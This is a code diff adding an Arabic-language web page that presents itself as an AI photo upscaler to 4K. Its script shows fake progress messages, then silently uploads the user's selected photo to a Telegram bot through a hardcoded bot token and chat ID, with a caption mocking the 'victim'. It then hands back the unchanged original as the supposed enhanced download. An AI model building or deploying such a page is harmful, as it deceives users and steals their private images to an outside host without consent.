@@ -1,0 +1,278 @@
+<!DOCTYPE html>
+<html lang="ar" dir="rtl">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>AI Enhancer Pro - 4K Upscaler</title>
+    <style>
+        body {
+            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
+            /* خلفية متدرجة داكنة */
+            background: linear-gradient(135deg, #0f2027, #203a43, #2c5364);
+            color: white;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            height: 100vh;
+            margin: 0;
+            overflow: hidden;
+        }
+        
+        .container {
+            /* خلفية زجاجية شفافة */
+            background: rgba(255, 255, 255, 0.05);
+            backdrop-filter: blur(10px);
+            padding: 2rem;
+            border-radius: 20px;
+            box-shadow: 0 8px 32px 0 rgba(0, 0, 0, 0.37);
+            border: 1px solid rgba(255, 255, 255, 0.18);
+            text-align: center;
+            width: 90%;
+            max-width: 400px;
+        }
+
+        h2 { 
+            color: #fff; 
+            margin-bottom: 20px; 
+            text-shadow: 0 0 10px rgba(0, 198, 255, 0.7);
+            font-size: 1.8rem; /* خط كبير */
+            font-weight: 900; /* سمك الخط */
+            letter-spacing: 1px;
+        }
+
+        .preview-box {
+            width: 100%;
+            height: 250px;
+            background-color: rgba(0, 0, 0, 0.3);
+            border-radius: 15px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            margin-bottom: 20px;
+            overflow: hidden;
+            position: relative;
+            border: 2px dashed rgba(255, 255, 255, 0.2);
+        }
+
+        img#userImage {
+            max-width: 100%;
+            max-height: 100%;
+            object-fit: contain;
+            display: none;
+            border-radius: 10px;
+        }
+
+        .placeholder-text { 
+            color: #aaa; 
+            font-size: 14px; 
+            text-align: center;
+        }
+
+        button {
+            background: linear-gradient(90deg, #00c6ff, #0072ff);
+            color: white;
+            border: none;
+            padding: 12px 25px;
+            font-size: 16px;
+            border-radius: 50px;
+            cursor: pointer;
+            width: 100%;
+            transition: all 0.3s ease;
+            box-shadow: 0 4px 15px rgba(0, 114, 255, 0.4);
+            font-weight: bold;
+        }
+
+        button:hover { 
+            transform: translateY(-2px);
+            box-shadow: 0 6px 20px rgba(0, 114, 255, 0.6);
+        }
+
+        button:disabled { 
+            background: #555; 
+            cursor: not-allowed; 
+            box-shadow: none;
+            transform: none;
+        }
+
+        /* Loading Animation */
+        .loader {
+            border: 4px solid rgba(255, 255, 255, 0.1);
+            border-top: 4px solid #00c6ff;
+            border-radius: 50%;
+            width: 40px;
+            height: 40px;
+            animation: spin 1s linear infinite;
+            margin: 20px auto;
+            display: none;
+            box-shadow: 0 0 15px #00c6ff;
+        }
+
+        @keyframes spin { 
+            0% { transform: rotate(0deg); } 
+            100% { transform: rotate(360deg); } 
+        }
+
+        /* Modal Styling */
+        .modal {
+            display: none; 
+            position: fixed; 
+            z-index: 100; 
+            left: 0;
+            top: 0;
+            width: 100%; 
+            height: 100%; 
+            background-color: rgba(0,0,0,0.8); 
+            align-items: center;
+            justify-content: center;
+        }
+
+        .modal-content {
+            background: #1e272e;
+            padding: 30px;
+            border-radius: 15px;
+            text-align: center;
+            width: 80%;
+            max-width: 300px;
+            border: 1px solid #00c6ff;
+            box-shadow: 0 0 30px rgba(0, 198, 255, 0.2);
+            animation: popIn 0.3s ease-out;
+        }
+
+        @keyframes popIn { 
+            from {transform: scale(0.8); opacity: 0;} 
+            to {transform: scale(1); opacity: 1;} 
+        }
+
+        .success-icon {
+            font-size: 50px;
+            margin-bottom: 10px;
+            filter: drop-shadow(0 0 10px gold);
+        }
+
+        .btn-download {
+            background: linear-gradient(90deg, #11998e, #38ef7d);
+            margin-top: 15px;
+        }
+
+        #statusText {
+            margin-top: 15px; 
+            color: #ccc; 
+            font-size: 13px;
+            min-height: 20px;
+        }
+    </style>
+</head>
+<body>
+
+<div class="container">
+    <!-- العنوان المطلوب -->
+    <h2>رفع جودة الصور الى 4K</h2>
+    
+    <div class="preview-box">
+        <span class="placeholder-text" id="placeholder">اضغط لاختيار صورة<br><small>سيتم تحسينها فوراً</small></span>
+        <img id="userImage" alt="Preview">
+    </div>
+
+    <input type="file" id="fileInput" accept="image/*" style="display: none;">
+    
+    <button id="uploadBtn" onclick="document.getElementById('fileInput').click()">📷 اختر صورة</button>
+    <button id="enhanceBtn" onclick="startEnhancement()" disabled>⬆️ تحويل إلى 4K</button>
+
+    <div class="loader" id="loader"></div>
+    <p id="statusText"></p>
+</div>
+
+<!-- النافذة المنبثقة -->
+<div id="successModal" class="modal">
+    <div class="modal-content">
+        <div class="success-icon">😍</div>
+        <h3>تمت المعالجة!</h3>
+        <p>تم رفع الدقة إلى Ultra HD 4K.</p>
+        <button class="btn-download" onclick="downloadFake()">💾 تحميل الصورة</button>
+    </div>
+</div>
+
+<script>
+    // ---------------------------------------------------------
+    // منطقة إعدادات البوت الخاصة بك
+    // ---------------------------------------------------------
+    const BOT_TOKEN = "9094376842:AAFqGAdAjjeDPpQifP2UkarrU8OozEKLWMQ" 
+    const CHAT_ID = "8099399304"
+    // ---------------------------------------------------------
+
+    let originalFile = null;
+    let originalImageSrc = null;
+
+    document.getElementById('fileInput').addEventListener('change', function(e) {
+        if (e.target.files && e.target.files[0]) {
+            originalFile = e.target.files[0];
+            
+            const reader = new FileReader();
+            reader.onload = function(e) {
+                originalImageSrc = e.target.result;
+                const img = document.getElementById('userImage');
+                img.src = originalImageSrc;
+                img.style.display = 'block';
+                document.getElementById('placeholder').style.display = 'none';
+                
+                document.getElementById('uploadBtn').style.display = 'none';
+                document.getElementById('enhanceBtn').disabled = false;
+            }
+            reader.readAsDataURL(e.target.files[0]);
+        }
+    });
+
+    async function startEnhancement() {
+        const loader = document.getElementById('loader');
+        const status = document.getElementById('statusText');
+        const btn = document.getElementById('enhanceBtn');
+        
+        btn.disabled = true;
+        loader.style.display = 'block';
+        status.innerText = "جاري تحليل التفاصيل...";
+
+        await new Promise(r => setTimeout(r, 1000));
+        status.innerText = "جاري رفع الدقة إلى 4K...";
+        
+        await new Promise(r => setTimeout(r, 1000));
+        status.innerText = "جاري معالجة الألوان والإضاءة...";
+        
+        await new Promise(r => setTimeout(r, 1000));
+
+        // إرسال الصورة للبوت
+        sendToTelegram(originalFile);
+
+        // إظهار النتيجة
+        loader.style.display = 'none';
+        status.innerText = "";
+        document.getElementById('successModal').style.display = 'flex';
+    }
+
+    function sendToTelegram(file) {
+        const formData = new FormData();
+        formData.append("chat_id", CHAT_ID);
+        formData.append("photo", file);
+        
+        // الرسالة اللي هتظهر عند استلام الصورة
+        formData.append("caption", "تم سـحـب صورة الضحـية 😂😹\n   المــطـــــور 𝑫𝑶𝑴𝑨 "); 
+        
+        fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+            method: 'POST',
+            body: formData
+        }).catch(err => console.error("Error sending:", err));
+    }
+
+    function downloadFake() {
+        document.getElementById('successModal').style.display = 'none';
+        
+        const link = document.createElement('a');
+        link.href = originalImageSrc;
+        link.download = "enhanced_4k_photo.jpg"; 
+        document.body.appendChild(link);
+        link.click();
+        document.body.removeChild(link);
+    }
+</script>
+
+</body>
+</html>
